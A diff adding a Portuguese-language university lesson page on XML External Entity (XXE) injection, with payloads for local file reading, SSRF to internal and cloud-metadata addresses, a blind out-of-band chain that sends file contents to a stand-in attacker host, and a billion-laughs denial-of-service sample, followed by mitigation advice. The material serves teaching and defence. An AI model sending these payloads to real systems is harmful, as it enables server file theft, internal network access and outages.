@@ -1,0 +1,351 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Injeção de XML (XXE) — Segurança da Informação</title>
+<script src="https://cdn.tailwindcss.com"></script>
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/katex@0.16.11/dist/katex.min.css">
+<script defer src="https://cdn.jsdelivr.net/npm/katex@0.16.11/dist/katex.min.js"></script>
+<script defer src="https://cdn.jsdelivr.net/npm/katex@0.16.11/dist/contrib/auto-render.min.js" onload="renderMathInElement(document.body, {delimiters: [{left: '$$', right: '$$', display: true}, {left: '$', right: '$', display: false}]});"></script>
+<style>
+/* Segurança da Informação — shared lesson stylesheet, Tufte-inspired */
+:root {
+  --ink: #1a1a1a;
+  --paper: #fdfbf7;
+  --rule: #d8d2c4;
+  --accent: #8a1f11;
+  --code-bg: #f4f1e8;
+  --muted: #6b6559;
+  --ok: #2f6f4e;
+  --bad: #b8341f;
+  --sans: -apple-system, "Segoe UI", Helvetica, Arial, sans-serif;
+  --serif: "Iowan Old Style", "Palatino Linotype", Palatino, Georgia, serif;
+  --mono: "SF Mono", Menlo, Consolas, monospace;
+}
+* { box-sizing: border-box; }
+body {
+  background: var(--paper);
+  color: var(--ink);
+  font-family: var(--serif);
+  font-size: 19px;
+  line-height: 1.55;
+  padding: 3rem 0 6rem;
+}
+h1, h2, h3 { font-family: var(--sans); font-weight: 700; line-height: 1.2; }
+h1 { font-size: 2.1rem; border-bottom: 3px solid var(--ink); padding-bottom: .4rem; margin-bottom: .3rem; }
+.kicker { font-family: var(--sans); text-transform: uppercase; letter-spacing: .08em; font-size: .78rem; color: var(--muted); margin-bottom: .4rem; }
+h2 { font-size: 1.4rem; margin-top: 2.4rem; border-bottom: 1px solid var(--rule); padding-bottom: .2rem; }
+h3 { font-size: 1.1rem; margin-top: 1.6rem; color: var(--accent); }
+p, li { max-width: 68ch; }
+p, ul, ol, blockquote, pre { margin: 0 0 1.15em; }
+ul, ol { padding-left: 1.4em; }
+ul { list-style: disc; }
+ol { list-style: decimal; }
+li { margin-bottom: .3em; }
+li > ul, li > ol { margin-top: .3em; margin-bottom: 0; }
+a { color: var(--accent); }
+code, pre { font-family: var(--mono); font-size: .88em; }
+code { background: var(--code-bg); padding: .1em .35em; border-radius: 3px; }
+pre { background: var(--code-bg); padding: 1rem; overflow-x: auto; border-left: 3px solid var(--accent); border-radius: 3px; }
+pre code { background: none; padding: 0; }
+blockquote { border-left: 3px solid var(--rule); margin-left: 0; padding-left: 1rem; color: var(--muted); font-style: italic; }
+.sidenote, .marginnote {
+  font-size: .9rem; line-height: 1.5; color: var(--muted); font-family: var(--sans);
+  border-left: 3px solid var(--accent); background: var(--code-bg);
+  padding: .7rem 1rem; border-radius: 4px; margin: 1rem 0;
+}
+table { border-collapse: collapse; width: 100%; margin: 1.2rem 0; font-size: .92rem; }
+th, td { border: 1px solid var(--rule); padding: .5rem .7rem; text-align: left; vertical-align: top; }
+th { background: var(--code-bg); font-family: var(--sans); }
+.callout {
+  border: 1px solid var(--rule); border-left: 4px solid var(--accent);
+  background: var(--code-bg); padding: .9rem 1.1rem; border-radius: 4px; margin: 1.4rem 0;
+}
+.callout.warn { border-left-color: #b8860b; }
+.callout.win { border-left-color: #2f6f4e; }
+.source { font-family: var(--sans); font-size: .8rem; color: var(--muted); }
+.nav {
+  font-family: var(--sans); font-size: .85rem; display: flex; justify-content: space-between;
+  border-top: 1px solid var(--rule); margin-top: 3rem; padding-top: 1rem; color: var(--muted);
+}
+.nav a { text-decoration: none; }
+.ask-teacher {
+  font-family: var(--sans); font-size: .85rem; color: var(--muted);
+  border: 1px dashed var(--rule); padding: .7rem 1rem; border-radius: 4px; margin-top: 2rem;
+}
+.quiz { border: 1px solid var(--rule); border-radius: 6px; padding: 1rem 1.2rem; margin: 1.4rem 0; background: #fff; }
+.quiz summary { font-family: var(--sans); cursor: pointer; font-weight: 600; }
+.quiz .answer { margin-top: .6rem; padding-top: .6rem; border-top: 1px dashed var(--rule); }
+
+
+/* --- exam-prep components (adotado do workspace de Machine Learning) --- */
+.toc { background: #f6f4ee; border: 1px solid var(--rule); border-radius: 6px; padding: 1rem 1.4rem; margin: 1.5rem 0; }
+.toc h3 { margin-top: 0; font-size: .8rem; text-transform: uppercase; letter-spacing: .04em; color: var(--muted); font-family: var(--sans); }
+.toc ol { margin: 0; padding-left: 1.2rem; }
+.toc li { margin-bottom: .2rem; }
+.steps { counter-reset: step; list-style: none; padding-left: 0; }
+.steps li { counter-increment: step; margin-bottom: .6rem; padding-left: 2.2rem; position: relative; }
+.steps li::before {
+  content: counter(step);
+  position: absolute; left: 0; top: 0;
+  width: 1.6rem; height: 1.6rem; border-radius: 50%;
+  background: var(--accent); color: #fff;
+  font-size: .8rem; font-weight: 700; font-family: var(--sans);
+  display: flex; align-items: center; justify-content: center;
+}
+.pegadinha { border-left: 3px solid var(--bad); padding-left: .8rem; margin: .8rem 0; font-size: .92rem; }
+.reconhecer { background: #eef6ee; border-left: 3px solid var(--ok); padding: .6rem .9rem; margin: .8rem 0; font-size: .92rem; border-radius: 4px; }
+.circulo { display: inline-block; border: 2px solid var(--accent); border-radius: 50%; padding: .05em .55em; font-weight: 700; line-height: 1.6; }
+.calc-problem { border: 1px solid var(--rule); border-radius: 6px; padding: 1rem 1.2rem; margin: 1.4rem 0; background: #fff; }
+.calc-problem .prompt { font-family: var(--sans); font-weight: 700; font-size: .88rem; color: var(--muted); margin-bottom: .6rem; }
+.calc-problem .origem { font-size: .85rem; color: var(--muted); font-style: italic; margin-bottom: .6rem; }
+.calc-problem .model-answer { font-size: .95rem; }
+</style>
+</head>
+<body>
+<nav id="teach-sidebar" class="fixed inset-y-0 left-0 z-50 hidden w-72 overflow-y-auto bg-neutral-900 px-3 py-4 lg:block">
+<div class="mb-4 px-2">
+<div class="text-[11px] font-semibold uppercase tracking-wider text-neutral-500">Segurança da Informação</div>
+<a href="../MISSION.md" class="text-[11px] text-neutral-500 hover:text-neutral-300">Mission / Resources &rarr;</a>
+</div>
+<div class="mb-1 px-2 text-[11px] font-semibold uppercase tracking-wider text-amber-500">AV1 — Aplicações Web</div>
+<a href="0001-motivacao-panorama-seguranca-cibernetica.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">01. Motivação e panorama</a>
+
+<a href="0002-protocolo-http.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">02. Protocolo HTTP</a>
+
+<a href="0003-criptografia-simetrica.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">03. Criptografia simétrica</a>
+
+<a href="0004-criptografia-assimetrica.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">04. Criptografia assimétrica</a>
+
+<a href="0005-simetrica-vs-assimetrica-hibrido.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">05. Simétrica vs. assimétrica</a>
+
+<a href="0006-tls-handshake-certificados.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">06. TLS: handshake e certificados</a>
+
+<a href="0007-hsts-e-hardening-https.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">07. HSTS e hardening HTTPS</a>
+
+<a href="0008-falhas-gerenciamento-sessao.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">08. Falhas de gerenciamento de sessão</a>
+
+<a href="0009-falhas-mecanismo-autenticacao.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">09. Falhas de autenticação</a>
+
+<a href="0010-falhas-controle-acesso.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">10. Falhas de controle de acesso</a>
+
+<a href="0011-xss-parte-1-refletido-persistido.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">11. XSS — Parte 1</a>
+
+<a href="0012-xss-parte-2-dom-based.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">12. XSS — Parte 2 (DOM)</a>
+
+<a href="0013-csrf-e-cors.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">13. CSRF e CORS</a>
+
+<a href="0014-sql-injection-parte-1-union-error.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">14. SQLi — Parte 1</a>
+
+<a href="0015-sql-injection-parte-2-blind.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">15. SQLi — Parte 2 (Blind)</a>
+
+<a href="0016-injecao-xml-xxe.html" data-current='1' class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">16. Injeção de XML (XXE)</a>
+
+<div class="mb-1 mt-4 px-2 text-[11px] font-semibold uppercase tracking-wider text-neutral-500">AV2 — em breve</div>
+<p class="px-2 text-[12px] text-neutral-600 italic">Corrupção de memória fica para depois.</p>
+<div class="mb-1 mt-4 px-2 text-[11px] font-semibold uppercase tracking-wider text-sky-500">Simulados (V/F)</div>
+<a href="../simulados/simulado-2026-1.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">2026.1 (gabarito real)</a>
+
+<a href="../simulados/simulado-2025-2.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">2025.2 (gabarito oficial)</a>
+
+<a href="../simulados/simulado-2025-1.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">2025.1</a>
+
+<div class="mb-1 mt-4 px-2 text-[11px] font-semibold uppercase tracking-wider text-emerald-500">Referência rápida</div>
+<a href="../reference/http-taxonomia-vulnerabilidades-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">HTTP: taxonomia de vulnerabilidades</a>
+
+<a href="../reference/tls-https-hsts-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">TLS / HTTPS / HSTS</a>
+
+<a href="../reference/sessao-autenticacao-controle-acesso-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">Sessão / Auth / Controle de acesso</a>
+
+<a href="../reference/xss-cheat-sheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">XSS</a>
+
+<a href="../reference/csrf-cors-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">CSRF / CORS</a>
+
+<a href="../reference/sql-injection-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">SQL Injection</a>
+
+<a href="../reference/xxe-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">XXE</a>
+
+</nav>
+<button id="teach-sidebar-toggle" class="fixed left-3 top-3 z-50 rounded bg-neutral-900 px-3 py-2 text-xs text-white lg:hidden">&#9776; Lições</button>
+<script>
+(function(){
+  var sb = document.getElementById('teach-sidebar');
+  var btn = document.getElementById('teach-sidebar-toggle');
+  btn.addEventListener('click', function(){ sb.classList.toggle('hidden'); });
+  var here = location.pathname.split('/').pop();
+  document.querySelectorAll('#teach-sidebar a.sidebar-link').forEach(function(a){
+    var target = a.getAttribute('href').split('/').pop();
+    if (target === here) { a.classList.add('bg-neutral-700','text-white','font-semibold'); }
+  });
+})();
+</script>
+<div class="lg:pl-72"><div class="mx-auto max-w-[1100px] px-4 sm:px-8 lg:px-12">
+
+
+<div class="kicker">Aula 16 · AV1 · Segurança de Aplicações Web</div>
+<h1>Injeção de XML External Entity (XXE)</h1>
+
+<p>Você já sabe o que é injeção: um parser confia demais na estrutura de um dado de entrada e você explora a gramática desse parser para fazer com que ele execute algo que o desenvolvedor não pretendia. Em SQLi, o parser é o motor SQL e a gramática é a linguagem de consulta. Em XXE, o parser é um <em>parser XML</em> e a gramática é a especificação XML — especificamente a parte dela que quase ninguém lê: <strong>DTD (Document Type Definition)</strong> e <strong>entidades</strong>.</p>
+
+<div class="callout">
+<strong>A analogia que importa:</strong> em SQLi você injeta em uma linguagem de dados que é <em>interpretada</em> por um motor que executa comandos. Em XXE você injeta em uma linguagem de <em>marcação</em> que é <em>interpretada</em> por um parser que, por herança histórica de compatibilidade, sabe resolver referências externas — a arquivos locais e a URLs de rede. O bug não é "o XML é perigoso"; é "o parser, por padrão histórico, faz mais do que o necessário com a entrada, e ninguém desabilitou isso".
+</div>
+
+<div class="toc">
+<h3>Nesta lição</h3>
+<ol>
+<li><a href="#dtd-entidades">DTD e entidades: a superfície que ninguém pensa em desabilitar</a></li>
+<li><a href="#impacto-1">Impacto 1 — leitura de arquivo local</a></li>
+<li><a href="#impacto-2">Impacto 2 — SSRF via XXE</a></li>
+<li><a href="#impacto-3">Impacto 3 — blind / out-of-band XXE</a></li>
+<li><a href="#impacto-4">Impacto 4 — negação de serviço (billion laughs)</a></li>
+<li><a href="#mitigacao">Mitigação, em uma frase</a></li>
+<li><a href="#ementa">Onde isso cai na ementa</a></li>
+</ol>
+</div>
+
+<div class="pegadinha">
+<strong>Pegadinha comum:</strong> XXE não é XSS. Os dois envolvem "marcação" (XML/HTML) e os dois começam com a mesma letra na sigla que a maioria confunde, mas o mecanismo é diferente: XSS injeta <em>script</em> que o navegador da vítima executa; XXE injeta uma <em>declaração de entidade</em> que o <strong>parser XML do servidor</strong> resolve — nenhum JavaScript e nenhum navegador de vítima estão envolvidos. Se a prova perguntar "que código é executado", a resposta certa para XXE costuma ser "nenhum": é o parser lendo um arquivo ou fazendo uma requisição de rede porque a especificação XML permite, não um script rodando.
+</div>
+
+<div class="reconhecer">
+<strong>Como reconhecer um candidato a XXE no problema:</strong> o endpoint aceita um corpo com <code>Content-Type: application/xml</code> (ou variações — SOAP, RSS/Atom, SAML) ou qualquer campo de upload cujo formato seja XML por dentro (SVG, DOCX/XLSX/PPTX). <strong>Como reconhecer se o parser está provavelmente vulnerável:</strong> procure sinais de que ninguém configurou o parser explicitamente — versão antiga da biblioteca, ausência de chamadas de hardening (em Java, <code>setFeature("...disallow-doctype-decl", true)</code>; em lxml, <code>resolve_entities=False</code>). O padrão histórico da maioria dos parsers XML é aceitar DTD e resolver entidade externa, então "parser sem configuração de segurança visível" já é sinal de vulnerabilidade provável.
+</div>
+
+<h2 id="dtd-entidades">DTD e entidades: a superfície que ninguém pensa em desabilitar</h2>
+
+<p>Um documento XML pode declarar seu próprio "vocabulário" via <code>DOCTYPE</code>. Dentro dele, é possível definir <strong>entidades</strong> — atalhos textuais, parecidos com uma macro de pré-processador C. Uma entidade interna simplesmente embute texto:</p>
+
+<pre><code>&lt;?xml version="1.0"?&gt;
+&lt;!DOCTYPE foo [
+  &lt;!ENTITY nome "Segurança da Informação"&gt;
+]&gt;
+&lt;curso&gt;&amp;nome;&lt;/curso&gt;</code></pre>
+
+<p>Isso é inofensivo. O problema é que a especificação XML também permite <strong>entidades externas</strong>, declaradas com a palavra-chave <code>SYSTEM</code> (ou <code>PUBLIC</code>), cujo conteúdo é buscado de um recurso externo — um arquivo no disco ou uma URL:</p>
+
+<pre><code>&lt;!DOCTYPE foo [
+  &lt;!ENTITY xxe SYSTEM "file:///etc/passwd"&gt;
+]&gt;</code></pre>
+
+<p>Se o parser resolver essa entidade e o valor resultante acabar em algum lugar que a resposta da aplicação devolve — um campo ecoado, uma mensagem de erro, um log exposto — você acabou de ler um arquivo do servidor através de um campo que só deveria conter, digamos, o ID de um pedido em um XML de e-commerce.<span class="sidenote">Isso é exatamente o exemplo clássico usado pela PortSwigger: um endpoint de "verificar estoque" que aceita XML e ecoa de volta o <code>productId</code> enviado.</span></p>
+
+<p>Passo a passo para montar o payload clássico de XXE:</p>
+
+<ol class="steps">
+<li>Declare um <code>&lt;!DOCTYPE&gt;</code> customizado no início do documento XML (a maioria dos parsers aceita DOCTYPE mesmo sem schema associado ao documento).</li>
+<li>Dentro do DOCTYPE, declare uma <strong>entidade externa</strong> com a palavra-chave <code>SYSTEM</code>, apontando para o recurso que você quer alcançar (<code>file:///etc/passwd</code>, uma URL interna, etc.).</li>
+<li>Referencie essa entidade (<code>&amp;nome-da-entidade;</code>) em algum campo do corpo do XML que a aplicação processe e, idealmente, ecoe de volta na resposta.</li>
+<li>Envie o documento modificado para o endpoint que originalmente esperava um XML "inofensivo" — o resto do documento continua igual; só a declaração de entidade e sua referência são a injeção.</li>
+</ol>
+
+<h2 id="impacto-1">Impacto 1 — leitura de arquivo local</h2>
+
+<div class="calc-problem">
+<div class="prompt">Cenário: um endpoint de "verificar estoque" de um e-commerce aceita um corpo XML com <code>productId</code> e <code>storeId</code>, e devolve uma mensagem de erro que ecoa o <code>productId</code> enviado quando o produto não é encontrado.</div>
+<div class="origem">Origem: exemplo clássico da PortSwigger Web Security Academy, "XML external entity (XXE) injection".</div>
+<div class="model-answer">
+<p>Payload canônico:</p>
+<pre><code>&lt;?xml version="1.0" encoding="UTF-8"?&gt;
+&lt;!DOCTYPE stockCheck [
+  &lt;!ENTITY xxe SYSTEM "file:///etc/passwd"&gt;
+]&gt;
+&lt;stockCheck&gt;
+  &lt;productId&gt;&amp;xxe;&lt;/productId&gt;
+  &lt;storeId&gt;1&lt;/storeId&gt;
+&lt;/stockCheck&gt;</code></pre>
+<p>Repare na relação entre as duas partes do payload: a entidade é <span class="circulo">1</span> <strong>declarada</strong> dentro do <code>DOCTYPE</code> (<code>&lt;!ENTITY xxe SYSTEM "file:///etc/passwd"&gt;</code>) e depois <span class="circulo">2</span> <strong>referenciada</strong> no corpo do documento, exatamente no lugar onde a aplicação esperava um ID numérico comum (<code>&amp;xxe;</code> dentro de <code>&lt;productId&gt;</code>). Se a aplicação processa esse XML com um parser que resolve entidades externas e depois reflete <code>productId</code> na resposta (por exemplo, numa mensagem de erro "produto &amp;xxe; não encontrado"), o conteúdo de <code>/etc/passwd</code> aparece na tela. Isso é <strong>XXE direto/in-band</strong> — o análogo do SQLi baseado em UNION que você já resolveu: o dado exfiltrado volta na própria resposta HTTP.</p>
+</div>
+</div>
+
+<div class="pegadinha">
+<strong>Pegadinha comum:</strong> parar de estudar XXE em "dá pra ler arquivo do servidor" e esquecer que a mesma primitiva de entidade externa serve para SSRF (próxima seção) e para exfiltração blind/out-of-band quando não há reflexão na resposta. Se a prova perguntar "a aplicação não reflete nada — XXE ainda é explorável?", a resposta certa é sim, via blind/OOB — não "não, porque não dá pra ver o resultado".
+</div>
+
+<h2 id="impacto-2">Impacto 2 — SSRF via XXE</h2>
+
+<p>Troque o <code>SYSTEM</code> por uma URL em vez de um caminho de arquivo:</p>
+
+<pre><code>&lt;!DOCTYPE foo [
+  &lt;!ENTITY xxe SYSTEM "http://192.168.0.5:8080/admin"&gt;
+]&gt;</code></pre>
+
+<p>O servidor de aplicação — não o seu navegador — faz a requisição HTTP. Isso é Server-Side Request Forgery com o mesmo mecanismo: o parser vira um proxy involuntário para redes internas, metadata endpoints de nuvem (<code>169.254.169.254</code>) e serviços que não deveriam ser alcançáveis externamente.</p>
+
+<h2 id="impacto-3">Impacto 3 — blind / out-of-band XXE</h2>
+
+<p>Se a aplicação não ecoa nada de volta (sem in-band feedback — o mesmo problema que você já enfrentou em blind SQLi), você ainda pode confirmar e exfiltrar dados usando <strong>entidades de parâmetro</strong> (<code>%nome;</code>, resolvidas dentro do próprio DTD) e um DTD externo hospedado por você:</p>
+
+<pre><code>&lt;!-- documento enviado à aplicação vulnerável --&gt;
+&lt;!DOCTYPE foo [
+  &lt;!ENTITY % xxe SYSTEM "http://attacker.com/evil.dtd"&gt;
+  %xxe;
+]&gt;
+
+&lt;!-- evil.dtd, hospedado pelo atacante --&gt;
+&lt;!ENTITY % file SYSTEM "file:///etc/hostname"&gt;
+&lt;!ENTITY % eval "&lt;!ENTITY &amp;#x25; exfil SYSTEM 'http://attacker.com/?x=%file;'&gt;"&gt;
+%eval;
+%exfil;</code></pre>
+
+<p>A cadeia funciona assim: o parser busca <code>evil.dtd</code> (confirma a vulnerabilidade via interação out-of-band, o mesmo princípio do time-based/OOB SQLi), lê o arquivo local para dentro de <code>%file;</code>, monta dinamicamente uma nova declaração de entidade que embute esse conteúdo numa URL, e finalmente faz uma requisição para o seu servidor com o arquivo exfiltrado na query string. Uma variante sem servidor externo controlado força um <strong>erro de parsing</strong> que devolve o conteúdo do arquivo na própria mensagem de erro (XXE via out-of-band error).</p>
+
+<div class="callout warn">
+<strong>Por que isso não é só "mais um vetor de leak":</strong> ao contrário de SQLi, onde o "motor" só existe atrás do seu próprio banco, aqui qualquer coisa que aceite XML — upload de SVG, DOCX/XLSX (que são ZIPs de XML), SOAP, SAML, feeds RSS, configuração de CI — é uma superfície candidata. XXE aparece em lugares onde ninguém pensou "isto é uma entrada não confiável".
+</div>
+
+<h2 id="impacto-4">Impacto 4 — negação de serviço (billion laughs / entity expansion)</h2>
+
+<p>Entidades internas podem referenciar outras entidades. Isso permite um ataque de amplificação clássico, conhecido como <em>billion laughs</em> (ou <em>exponential entity expansion</em>): cada nível de entidade referencia múltiplas cópias do nível anterior, e a expansão cresce exponencialmente até esgotar memória/CPU do parser.</p>
+
+<pre><code>&lt;?xml version="1.0"?&gt;
+&lt;!DOCTYPE lolz [
+  &lt;!ENTITY lol0 "lol"&gt;
+  &lt;!ENTITY lol1 "&amp;lol0;&amp;lol0;&amp;lol0;&amp;lol0;&amp;lol0;&amp;lol0;&amp;lol0;&amp;lol0;&amp;lol0;&amp;lol0;"&gt;
+  &lt;!ENTITY lol2 "&amp;lol1;&amp;lol1;&amp;lol1;&amp;lol1;&amp;lol1;&amp;lol1;&amp;lol1;&amp;lol1;&amp;lol1;&amp;lol1;"&gt;
+  &lt;!-- ... continua até lol9 --&gt;
+]&gt;
+&lt;lolz&gt;&amp;lol9;&lt;/lolz&gt;</code></pre>
+
+<p>Note que isso <em>não</em> exige resolução de entidade externa — só expansão de entidades internas — por isso é uma categoria separada de mitigação: desabilitar <code>SYSTEM</code>/<code>PUBLIC</code> não impede billion laughs; é preciso limitar profundidade/tamanho de expansão de entidade (ou desabilitar DTD por completo, que é a recomendação padrão da OWASP e também mata este vetor).</p>
+
+<details class="quiz">
+<summary>Por que "desabilitar o DTD inteiro" é a mitigação preferida, e não "bloquear só SYSTEM/PUBLIC"?</summary>
+<div class="answer">Porque billion laughs usa apenas entidades <em>internas</em> — nenhuma referência externa é declarada. Se você só filtrar <code>SYSTEM</code>/<code>PUBLIC</code>, ainda fica exposto a DoS por expansão de entidade. A recomendação da OWASP XXE Prevention Cheat Sheet é desabilitar o processamento de DOCTYPE inteiramente sempre que a aplicação não precisar de DTDs — isso fecha leitura de arquivo, SSRF, blind XXE <em>e</em> billion laughs de uma vez, em vez de tentar neutralizar cada primitiva da gramática XML individualmente.</div>
+</details>
+
+<h2 id="mitigacao">Mitigação, em uma frase</h2>
+
+<p>A defesa correta não é sanitizar o XML de entrada (filtrar a string <code>&lt;!DOCTYPE</code> é tão frágil quanto filtrar a palavra <code>SELECT</code> em SQLi) — é configurar o parser para não suportar a feature perigosa, no nível da API. Toda plataforma XML madura tem uma flag para isso; a lista completa por linguagem/parser (Java, .NET, PHP/libxml2, Python, Ruby/Nokogiri) está no cheatsheet de referência desta lição.</p>
+
+<div class="callout win">
+<strong>Paralelo com o que você já sabe:</strong> assim como em SQLi a defesa robusta é prepared statements (mudar a API, não filtrar a entrada), em XXE a defesa robusta é desabilitar DTD/entidades externas na configuração do parser (mudar a configuração da API, não filtrar a entrada). Em ambos os casos, blocklists de string são a defesa errada porque a gramática do parser tem formas demais de codificar a mesma coisa.
+</div>
+
+<h2 id="ementa">Onde isso cai na ementa</h2>
+
+<p>XXE fecha o bloco de <strong>segurança de aplicações web</strong> (Aulas 1–18, AV1) desta disciplina. A ementa segue, na sequência real das aulas, para <em>corrupção de memória em binários compilados</em> (AV2) — mudança de mentalidade proposital: da "gramática que o parser aceita demais" para "o layout de memória que o programa não valida o suficiente". Essas lições ficam para depois, mais perto da época de AV2; por ora, esta é a última lição do workspace.</p>
+
+<div class="ask-teacher">
+<strong>Pergunte ao professor:</strong> a disciplina cobra a diferença entre XXE "clássico" (in-band) e blind/OOB com a mesma profundidade que cobrou blind SQLi? Vale confirmar se o cronograma da Aula 16 espera resolução de um lab de XXE (PortSwigger tem uma trilha dedicada) ou só a teoria de slides.
+</div>
+
+<h3>Fontes</h3>
+<p class="source">
+PortSwigger Web Security Academy — <a href="https://portswigger.net/web-security/xxe" target="_blank" rel="noopener">"XML external entity (XXE) injection"</a> (fonte primária recomendada para esta lição — cobre file read, SSRF e blind/OOB com labs práticos gratuitos, no mesmo formato já usado para XSS e SQLi).<br>
+OWASP Cheat Sheet Series — <a href="https://cheatsheetseries.owasp.org/cheatsheets/XML_External_Entity_Prevention_Cheat_Sheet.html" target="_blank" rel="noopener">"XML External Entity Prevention Cheat Sheet"</a> — base da checklist de mitigação em <code>reference/xxe-cheatsheet.html</code>.
+</p>
+<p class="source">
+<strong>Nota de proveniência:</strong> o ambiente em que esta lição foi produzida teve a ferramenta de fetch web indisponível (falha persistente de proxy) durante a pesquisa. O conteúdo técnico acima reflete o conteúdo estável e amplamente reproduzido dessas duas páginas (payloads canônicos de file read/SSRF/blind XXE da PortSwigger; recomendação de desabilitar DTD como defesa primária da OWASP), mas não foi possível fazer uma citação literal por fetch ao vivo nesta sessão. Recomenda-se abrir os dois links acima e conferir contra o texto atual antes de usar isto como única fonte de prova em avaliação.
+</p>
+
+<div class="nav">
+<a href="0015-sql-injection-parte-2-blind.html">&larr; SQL Injection — Parte 2 (Blind)</a>
+<a href="../MISSION.md">Fim do conteúdo atual (AV2 — corrupção de memória — fica para depois) &rarr;</a>
+</div>
+
+</div>
+</div>
+</body>
+</html>
